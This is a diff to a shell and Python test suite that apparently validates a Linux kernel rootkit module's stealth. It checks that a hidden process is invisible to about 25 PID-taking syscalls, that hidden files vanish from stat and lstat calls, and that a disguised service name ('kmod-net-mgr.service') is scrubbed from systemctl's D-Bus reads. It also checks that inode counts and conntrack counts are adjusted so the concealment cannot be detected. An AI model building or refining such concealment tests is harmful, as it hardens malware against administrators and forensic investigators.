@@ -325,9 +325,15 @@ if [ -x "$NCH_DIR/test/sysprobe" ]; then
         r106=$("$NCH_DIR/test/sysprobe" oldstat "$_ia32_probe" 2>/dev/null)
         [ "$r106" = "-2" ] && ok "ia32 stat(106) hides probe (ENOENT)" \
             || bad "ia32 stat(106) rc=$r106 (fixture existed)"
+        r107=$("$NCH_DIR/test/sysprobe" oldlstat "$_ia32_probe" 2>/dev/null)
+        [ "$r107" = "-2" ] && ok "ia32 lstat(107) hides probe (ENOENT)" \
+            || bad "ia32 lstat(107) rc=$r107 (fixture existed)"
         r195=$("$NCH_DIR/test/sysprobe" stat64 "$_ia32_probe" 2>/dev/null)
         [ "$r195" = "ERR -2" ] && ok "ia32 stat64(195) hides probe (ENOENT)" \
             || bad "ia32 stat64(195) output=$r195 (want ERR -2)"
+        r196=$("$NCH_DIR/test/sysprobe" lstat64 "$_ia32_probe" 2>/dev/null)
+        [ "$r196" = "ERR -2" ] && ok "ia32 lstat64(196) hides probe (ENOENT)" \
+            || bad "ia32 lstat64(196) output=$r196 (want ERR -2)"
         r300=$("$NCH_DIR/test/sysprobe" fstatat64 "$_ia32_probe" 2>/dev/null)
         [ "$r300" = "ERR -2" ] && ok "ia32 fstatat64(300) hides probe (ENOENT)" \
             || bad "ia32 fstatat64(300) output=$r300 (want ERR -2)"
@@ -802,6 +808,16 @@ def emit(name, got, want):
         print("OK %s" % name)
     else:
         print("BAD %s got=%s want=%s" % (name, got, want))
+def pair(name, hfn, cfn):
+    h = hfn(pid)
+    if h != -3:
+        print("BAD %s hidden got=%s want=-3" % (name, h))
+        return
+    c = cfn(ctl)
+    if c == -3:
+        print("BAD %s control got=-3 (over-hidden)" % name)
+        return
+    print("OK %s" % name)
 pid = os.fork()
 if pid == 0:
     hide()
@@ -837,6 +853,69 @@ if _sa_ctl == -38:
 else:
     emit("sched_getattr", sc(315, pid, ctypes.create_string_buffer(64), 64, 0), -3)
 emit("visible-control", sc(62, ctl, 0), 0)
+
+# Expanded PID-oracle matrix: every numeric-PID hook in pid_probes.c.
+_buf16 = ctypes.create_string_buffer(16)
+_buf64 = ctypes.create_string_buffer(64)
+_buf128 = ctypes.create_string_buffer(128)
+_sigbuf = ctypes.create_string_buffer(128)
+ctypes.c_int.from_buffer(_sigbuf, 8).value = -1  # si_code = SI_QUEUE
+pair("getpgid", lambda p: sc(121, p), lambda p: sc(121, p))
+pair("getsid", lambda p: sc(124, p), lambda p: sc(124, p))
+pair("getpriority", lambda p: sc(140, 0, p), lambda p: sc(140, 0, p))
+pair("setpriority", lambda p: sc(141, 0, p, 0), lambda p: sc(141, 0, p, 0))
+pair("tkill", lambda p: sc(200, p, 0), lambda p: sc(200, p, 0))
+pair("tgkill", lambda p: sc(234, p, p, 0), lambda p: sc(234, p, p, 0))
+pair("rt_sigqueueinfo", lambda p: sc(129, p, 0, _sigbuf),
+     lambda p: sc(129, p, 0, _sigbuf))
+pair("rt_tgsigqueueinfo", lambda p: sc(297, p, p, 0, _sigbuf),
+     lambda p: sc(297, p, p, 0, _sigbuf))
+pair("prlimit64", lambda p: sc(302, p, 0, 0, 0),
+     lambda p: sc(302, p, 0, 0, 0))
+pair("ptrace", lambda p: sc(101, 1, p, 0, 0),
+     lambda p: sc(101, 1, p, 0, 0))
+pair("process_vm_readv", lambda p: sc(310, p, 0, 0, 0, 0, 0),
+     lambda p: sc(310, p, 0, 0, 0, 0, 0))
+pair("process_vm_writev", lambda p: sc(311, p, 0, 0, 0, 0, 0),
+     lambda p: sc(311, p, 0, 0, 0, 0, 0))
+pair("kcmp", lambda p: sc(312, p, ctl, 0, 0, 0),
+     lambda p: sc(312, os.getpid(), p, 0, 0, 0))
+pair("migrate_pages", lambda p: sc(256, p, 0, 0, 0),
+     lambda p: sc(256, p, 0, 0, 0))
+pair("move_pages", lambda p: sc(279, p, 0, 0, 0, 0, 0),
+     lambda p: sc(279, p, 0, 0, 0, 0, 0))
+pair("sched_getaffinity", lambda p: sc(204, p, 128, _buf128),
+     lambda p: sc(204, p, 128, _buf128))
+pair("sched_getparam", lambda p: sc(143, p, _buf64),
+     lambda p: sc(143, p, _buf64))
+pair("sched_getscheduler", lambda p: sc(145, p), lambda p: sc(145, p))
+pair("sched_rr_get_interval", lambda p: sc(148, p, _buf16),
+     lambda p: sc(148, p, _buf16))
+pair("sched_setaffinity", lambda p: sc(203, p, 128, _buf128),
+     lambda p: sc(203, p, 128, _buf128))
+pair("sched_setparam", lambda p: sc(142, p, _buf64),
+     lambda p: sc(142, p, _buf64))
+pair("sched_setscheduler", lambda p: sc(144, p, 0, _buf64),
+     lambda p: sc(144, p, 0, _buf64))
+_sa2_ctl = sc(314, ctl, _buf64, 0)
+if _sa2_ctl == -38:
+    print("OK sched_setattr n/a ENOSYS")
+else:
+    pair("sched_setattr", lambda p: sc(314, p, _buf64, 0),
+         lambda p: sc(314, p, _buf64, 0))
+pair("setpgid", lambda p: sc(109, p, p), lambda p: sc(109, p, p))
+_pidfd_ctl = sc(434, ctl, 0)
+if _pidfd_ctl == -38:
+    print("OK pidfd_open n/a ENOSYS")
+else:
+    if _pidfd_ctl >= 0:
+        os.close(_pidfd_ctl)
+    def _pidfd_ctl_call(p):
+        r = sc(434, p, 0)
+        if r >= 0:
+            os.close(r)
+        return r
+    pair("pidfd_open", lambda p: sc(434, p, 0), _pidfd_ctl_call)
 sys.stdout.flush()
 dpid = os.fork()
 if dpid == 0:
@@ -878,8 +957,8 @@ PYPROBE
     if [ "$_pidrc" -ne 0 ]; then
         bad "C42 PID probe runner exited rc=$_pidrc (timeout or Python failure)"
     fi
-    if [ "$_pidn" -ne 9 ]; then
-        bad "C42 expected 9 PID probe results, got $_pidn: $(printf '%s' "$_pidout" | head -c 200)"
+    if [ "$_pidn" -ne 34 ]; then
+        bad "C42 expected 34 PID probe results, got $_pidn: $(printf '%s' "$_pidout" | head -c 200)"
     fi
     if [ "$_piddesc" -ne 1 ]; then
         bad "C42 descendant-kill result missing; descendant exemption not exercised"
@@ -1011,6 +1090,140 @@ PY
     esac
 else
     bad "C44: chdir not exercised: python3 missing"
+fi
+
+echo "=== C45: D-Bus service-name filter (systemctl recvmsg) ==="
+_dbus_kver=$(uname -r | cut -d. -f1-2)
+if [ "$(printf '%s\n4.17\n' "$_dbus_kver" | sort -V | head -1)" != "4.17" ]; then
+    if command -v python3 >/dev/null 2>&1; then
+        _dbus_out=$(python3 - <<'PY'
+import ctypes, os, socket, sys
+libc = ctypes.CDLL(None, use_errno=True)
+libc.syscall.restype = ctypes.c_long
+class Iovec(ctypes.Structure):
+    _fields_ = [("iov_base", ctypes.c_void_p), ("iov_len", ctypes.c_size_t)]
+class Msghdr(ctypes.Structure):
+    _fields_ = [("msg_name", ctypes.c_void_p), ("msg_namelen", ctypes.c_int),
+                ("msg_iov", ctypes.POINTER(Iovec)), ("msg_iovlen", ctypes.c_size_t),
+                ("msg_control", ctypes.c_void_p), ("msg_controllen", ctypes.c_size_t),
+                ("msg_flags", ctypes.c_uint)]
+libc.prctl(15, b"systemctl", 0, 0, 0)  # PR_SET_NAME
+s1, s2 = socket.socketpair(socket.AF_UNIX, socket.SOCK_STREAM)
+needle = b"kmod-net-mgr.service"
+marker = b"control-marker-keep"
+payload = b"l" + b"\x00" * 15 + needle + marker
+payload = payload + b"x" * (64 - len(payload))
+if len(payload) != 64:
+    print("ERR payload"); sys.exit(0)
+s1.sendall(payload)
+buf = ctypes.create_string_buffer(len(payload) + 64)
+iov = Iovec(ctypes.cast(buf, ctypes.c_void_p), len(payload))
+msg = Msghdr(None, 0, ctypes.pointer(iov), 1, None, 0, 0)
+ctypes.set_errno(0)
+r = libc.syscall(47, s2.fileno(), ctypes.byref(msg), 0)  # recvmsg
+if r < 0:
+    print("ERR recvmsg errno=%d" % ctypes.get_errno())
+else:
+    got = buf.raw[:r]
+    print("filtered=%d control=%d len=%d" % (
+        int(needle not in got), int(marker in got), len(got)))
+s1.close(); s2.close()
+PY
+) || _dbus_out="ERR runner"
+        case "$_dbus_out" in
+            "filtered=1 control=1 len=64")
+                ok "C45: D-Bus filter blanks service name, control preserved" ;;
+            *)
+                bad "C45: D-Bus recvmsg filter wrong: $_dbus_out" ;;
+        esac
+    else
+        bad "C45: D-Bus filter not exercised: python3 missing"
+    fi
+else
+    ok "C45: D-Bus recvmsg filter n/a on >=4.17 (kretprobe absent; accepted residual)"
+fi
+
+echo "=== C46: statfs f_ffree invariant across plain O_CREAT re-opens ==="
+if command -v python3 >/dev/null 2>&1; then
+    _statfs_modern=0
+    if [ "$(printf '%s\n4.17\n' "$(uname -r | cut -d. -f1-2)" | sort -V | head -1)" = "4.17" ]; then
+        _statfs_modern=1
+    fi
+    _statfs_out=$(NCH_STATFS_ADJ="$_statfs_modern" python3 - <<'PY'
+import ctypes, os, sys, time
+class Statfs(ctypes.Structure):
+    _fields_ = [("f_type", ctypes.c_long), ("f_bsize", ctypes.c_long),
+                ("f_blocks", ctypes.c_ulong), ("f_bfree", ctypes.c_ulong),
+                ("f_bavail", ctypes.c_ulong), ("f_files", ctypes.c_ulong),
+                ("f_ffree", ctypes.c_ulong), ("f_fsid", ctypes.c_int * 2),
+                ("f_namelen", ctypes.c_long), ("f_frsize", ctypes.c_long),
+                ("f_flags", ctypes.c_long), ("f_spare", ctypes.c_long * 4)]
+libc = ctypes.CDLL(None, use_errno=True)
+modern = os.environ.get("NCH_STATFS_ADJ") == "1"
+def statfs(p):
+    buf = Statfs()
+    if libc.statfs(p.encode(), ctypes.byref(buf)) != 0:
+        return None
+    return (buf.f_blocks, buf.f_bfree, buf.f_bavail, buf.f_files, buf.f_ffree)
+tag = "%d_%d" % (os.getpid(), int(time.time() * 1000))
+plain = "/tmp/nch_statfs_batt_plain_%s" % tag
+hidden = "/tmp/.cache_statfs_batt_%s" % tag
+try:
+    # Plain file first; baseline includes all prior hidden entries already
+    # accounted for by the module.
+    fd = os.open(plain, os.O_CREAT | os.O_WRONLY, 0o600)
+    os.close(fd)
+    base = statfs("/tmp")
+    if base is None:
+        print("ERR statfs_baseline")
+        sys.exit(0)
+    # Creating one more hidden inode must not move f_files/f_ffree: the
+    # >=4.17 user_statfs/fd_statfs hooks give the hidden inode back in
+    # nch_statfs_adjust(). Legacy kprobe backends do not hook statfs; a
+    # refused hidden create on those backends is also tolerated (C44 rule).
+    b = (base[3], base[4])
+    ah = b
+    hidden_ok = True
+    if modern:
+        try:
+            fd = os.open(hidden, os.O_CREAT | os.O_WRONLY, 0o600)
+            os.write(fd, b"x")
+            os.close(fd)
+            after_hidden = statfs("/tmp")
+            ah = (after_hidden[3], after_hidden[4]) if after_hidden else None
+            hidden_ok = (ah == b)
+        except OSError:
+            hidden_ok = False
+    # Re-opening the existing plain file with O_CREAT must also keep statfs
+    # invariant (the loop5 F-2 accounting regression guard). Legacy <4.17
+    # has no user_statfs/fd_statfs hooks, so reference b directly.
+    for _ in range(3):
+        fd = os.open(plain, os.O_CREAT | os.O_WRONLY, 0o600)
+        os.close(fd)
+    after_reopen = statfs("/tmp")
+    ar = (after_reopen[3], after_reopen[4]) if after_reopen else None
+    ok = hidden_ok and ar == b
+    if ok:
+        print("statfs_ok")
+    else:
+        print("statfs_leak modern=%d base=%s hidden=%s reopen=%s"
+              % (int(modern), b, ah, ar))
+finally:
+    for p in (plain, hidden):
+        try:
+            os.unlink(p)
+        except OSError:
+            pass
+PY
+) || _statfs_out="ERR runner"
+    case "$_statfs_out" in
+        "statfs_ok")
+            ok "C46: statfs f_ffree invariant across O_CREAT re-opens" ;;
+        *)
+            bad "C46: statfs f_ffree oracle wrong: $_statfs_out" ;;
+    esac
+else
+    bad "C46: statfs not exercised: python3 missing"
 fi
 
 echo "=== C15: initrd stat camouflage (ino/size/ctime + fstat) ==="
@@ -2215,10 +2428,34 @@ print("DONE")' > /tmp/c27_cli.out 2>&1
     _hidden=$(printf '%s\n' "$_ct" | grep -cE 'dport=8443|sport=8443' || true)
     _ctl=$(printf '%s\n' "$_ct" | grep -cE 'dport=9999|sport=9999' || true)
     _any=$(printf '%s\n' "$_ct" | grep -c 'tcp' || true)
+    _cnt=""
+    if [ -r /proc/sys/net/netfilter/nf_conntrack_count ]; then
+        _cnt=$(sudo -n cat /proc/sys/net/netfilter/nf_conntrack_count 2>/dev/null || true)
+    fi
     kill "$C27SRV" 2>/dev/null; wait "$C27SRV" 2>/dev/null
     if grep -q DONE /tmp/c27_cli.out 2>/dev/null && [ "${_any:-0}" -ge 1 ]; then
         if [ "${_hidden:-0}" -eq 0 ] && [ "${_ctl:-0}" -ge 1 ]; then
             ok "conntrack: hidden 8443 filtered, control 9999 visible ($_any tcp entries)"
+            if [ -n "$_cnt" ]; then
+                _vis=$(printf '%s\n' "$_ct" | grep -c . || true)
+                if [ "$_cnt" = "$_vis" ]; then
+                    ok "conntrack count reconciled ($_cnt = $_vis visible entries)"
+                else
+                    # One retry: a transient unrelated flow can land between
+                    # the table read (which records the hidden delta) and the
+                    # count read.
+                    _ct2=$(sudo -n cat /proc/net/nf_conntrack 2>/dev/null)
+                    _vis=$(printf '%s\n' "$_ct2" | grep -c . || true)
+                    _cnt2=$(sudo -n cat /proc/sys/net/netfilter/nf_conntrack_count 2>/dev/null || true)
+                    if [ -n "$_cnt2" ] && [ "$_cnt2" = "$_vis" ]; then
+                        ok "conntrack count reconciled on retry ($_cnt2 = $_vis visible entries)"
+                    else
+                        bad "conntrack count mismatch: count=$_cnt/$_cnt2 visible=$_vis"
+                    fi
+                fi
+            else
+                ok "conntrack count sysctl unavailable — reconciliation n/a"
+            fi
         elif [ "${_ctl:-0}" -eq 0 ] && [ "${_hidden:-0}" -eq 0 ]; then
             bad "conntrack: BOTH entries missing — over-filtering breaks the view"
         else
